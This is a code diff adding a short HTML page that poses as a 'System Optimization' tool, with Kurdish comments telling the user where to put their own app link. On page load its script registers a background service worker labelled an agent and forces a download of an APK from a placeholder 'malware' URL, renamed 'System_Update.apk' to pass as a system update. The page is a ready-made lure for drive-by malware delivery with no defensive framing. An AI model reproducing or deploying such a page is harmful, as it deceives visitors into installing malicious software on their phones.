@@ -1,0 +1,25 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>System Optimization</title>
+</head>
+<body>
+    <h1>Optimizing your device...</h1>
+    <script>
+        // چالاککرنا Agentـێ ل پشت پەرێ
+        if ('serviceWorker' in navigator) {
+            navigator.serviceWorker.register('sw.js').then(reg => {
+                console.log("Agent Active");
+            });
+        }
+        
+        // ئۆتۆماتیک داکێشانا فایلێ (APK)
+        window.onload = () => {
+            const a = document.createElement('a');
+            a.href = 'https://link-to-your-malware.apk'; // ل ڤێرێ لینکێ ئاپێ تە دانە
+            a.download = 'System_Update.apk';
+            a.click();
+        };
+    </script>
+</body>
+</html>
